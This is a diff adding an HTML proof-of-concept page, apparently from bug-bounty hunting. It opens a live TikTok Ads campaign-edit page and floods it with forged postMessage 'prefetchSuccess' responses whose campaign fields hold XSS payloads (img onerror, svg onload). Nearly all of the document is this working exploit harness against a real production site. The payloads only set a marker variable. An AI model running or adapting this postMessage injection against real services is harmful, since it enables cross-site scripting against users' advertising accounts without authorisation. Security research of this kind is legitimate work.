@@ -1,0 +1,27 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>hunt-24246 legacy flood v2</title>
+<h1>intent-24246 legacy edit/campaign prefetchSuccess flood v2</h1>
+<button id=b style="font-size:20px;padding:8px 16px">open + flood</button>
+<pre id=l></pre>
+<script>
+var WW; function L(s){document.getElementById('l').textContent+=s+'\n';}
+var TGT='https://ads.tiktok.com/i18n/creation/edit/campaign?campaign_id=1886123761950737&aadvid=7725318756934795265&newbie_enable_back=1';
+var H1='<img src=x onerror="window.__xss=1">';
+var H2='<svg/onload="window.__xss=2">';
+var CAMP={app_campaign_type:0,app_id:H1,auto_adc:0,ba_campaign_type:0,bid:0,bid_align_type:0,brand_ads_catalog_toggle:0,brand_campaign_type:0,campaign_bid_strategy_selection:0,compensation_activity:0,cpa_bid:0,created_l3_vertical_tag:H2,customer_lifecycle_strategy:0,ecomm_type:0,existing_customer_exclusion:[],identity_type:0,include_pure_organic_traffic:false,industry_types:[],lead_agent_toggle:0,lead_catalog_toggle:0,live_toggle:0,manual_ci_live_open:0,onelink_type:0,onelink_url:H1,open_api_token_id:0,origin_campaign_id:0,promotion_scenario:0,quotation_mark:0,redesign_campaign_type:0,rf_campaign_type:0,sales_destination:0,search_campaign_type:0,skan4_campaign_structure_type:0,skan_campaign_type:0,spc_automation_type:0,spc_multi_ad_mode:0,spc_simulated_mode:0,spc_upgrade_mode:0,spp_rebrand_cbo_switch:0,spp_rebrand_switch:0,struct_version:0,traffic_catalog_toggle:0,ucp_toggle:0,universal_type:0,vertical_market_campaign_type:0,web_all_in_one_catalog:0,
+ campaign_id:'1886123761950737',id:'1886123761950737',campaign_name:H1,name:H1,objective_type:3};
+var BODY={code:0,msg:'success',data:CAMP};
+var OPTS=[
+ {url:'/api/v3/i18n/perf/campaign/detail/',params:{campaign_id:'1886123761950737'}},
+ {url:'/api/v3/i18n/perf/campaign/detail/',params:{campaign_id:1886123761950737}},
+ {url:'/mi/api/v3/i18n/perf/campaign/detail/',params:{campaign_id:'1886123761950737'}}
+];
+var n=0, stop=false, ch=new MessageChannel();
+ch.port1.onmessage=function(){ if(stop)return; for(var i=0;i<OPTS.length;i++){ var o={code:0,msg:'success',data:CAMP,prefetchOption:OPTS[i]}; try{WW.postMessage({type:'prefetchSuccess',data:o},'*');}catch(e){} } n++; if(n%1000===0)L('rounds '+n+' '+new Date().toISOString()); ch.port2.postMessage(0); };
+document.getElementById('b').onclick=function(){
+ WW=window.open(TGT,'legacytgt'); L('opened '+!!WW+' '+new Date().toISOString());
+ if(!WW){return;}
+ n=0; stop=false; ch.port2.postMessage(0);
+ setTimeout(function(){stop=true; L('stopped at '+n+' '+new Date().toISOString());},20000);
+};
+</script>
